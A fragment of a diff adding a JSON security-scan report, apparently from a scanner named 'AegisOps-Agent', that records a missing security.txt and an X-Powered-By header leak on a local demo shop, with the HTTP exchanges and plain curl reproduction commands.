+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "not found",
+          "response_body_truncated": false
+        },
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765/security.txt",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 404,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "not found",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765/.well-known/security.txt",
+        "curl -i http://127.0.0.1:8765/security.txt"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765/.well-known/security.txt",
+        "curl -i http://127.0.0.1:8765/security.txt"
+      ],
+      "sha256": "206698a4788de7a486d45c9ebca18f8eae5f1692126ae7ea635ca1feb3ac8ad7"
+    },
+    {
+      "finding": "info-leak|X-Powered-By header discloses stack|http://127.0.0.1:8765",
+      "check": "info-leak",
+      "title": "X-Powered-By header discloses stack",
+      "severity": "low",
+      "target": "http://127.0.0.1:8765",
+      "evidence": "DemoStack/0.9",
+      "exchanges": [
+        {
+          "method": "GET",
+          "url": "http://127.0.0.1:8765",
+          "request_headers": {
+            "User-Agent": "AegisOps-Agent/1.0"
+          },
+          "request_body": "",
+          "request_body_truncated": false,
+          "status": 200,
+          "response_headers": {
+            "Server": "BaseHTTP/0.6 Python/3.12.3",
+            "Date": "Tue, 08 Dec 2026 08:20:22 GMT",
+            "Content-Type": "text/html",
+            "X-Powered-By": "DemoStack/0.9",
+            "Set-Cookie": "__Host-session=demo-session; Path=/",
+            "Access-Control-Allow-Origin": "*",
+            "Access-Control-Allow-Credentials": "true",
+            "Cache-Control": "public, max-age=3600"
+          },
+          "response_body": "<h1>Demo Shop</h1><link rel='canonical' href='https://127.0.0.1:8765/'><p>Welcome.</p><script src='/static/app.js'></script>",
+          "response_body_truncated": false
+        }
+      ],
+      "curl": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "reproduce": [
+        "curl -i http://127.0.0.1:8765"
+      ],
+      "sha256": "43c2e1c76f272276bedeae5cbe0ecf29cecd3b6da8617c304a99da842eef626a"
+    }
+  ]
+}
